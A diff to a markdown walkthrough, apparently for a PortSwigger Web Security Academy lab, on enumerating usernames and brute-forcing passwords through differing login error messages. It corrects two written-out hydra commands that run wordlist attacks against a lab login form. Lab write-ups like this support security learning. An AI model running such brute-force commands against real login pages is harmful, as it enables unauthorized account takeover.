@@ -20,21 +20,20 @@
 
     2. Observe the page response and notice *"Invalid username"*.
     
-    3. 
-        Find out the username.
+    3. Find out the username.
         ```sh
         hydra -V -I -L usernames.txt -p meow uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=meow:Invalid username" 
         ```
 
-    4. Sumbit an invalid password.
+    4. Sumbit an invalid password, with the valid username.
 
     5. Observe the page response and notice *"Invalid password"*.
 
-    6. 
-        Find out the password.
+    6. Find out the password.
         ```sh
-        hydra -V -I -l meow -p passwords.txt uuid.web-security-academy.net https-post-form "/login:username=meow&password=^PASS^:Incorrect password" 
+        hydra -V -I -l *valid* -P passwords.txt uuid.web-security-academy.net https-post-form "/login:username=*valid*&password=^PASS^:Incorrect password" 
         ```
+    7. Boom
 
 - Note
     > Using `hydra` can be tricky to use. *View-source* `⌘ ⌥ U` when using `hydra`. <br>
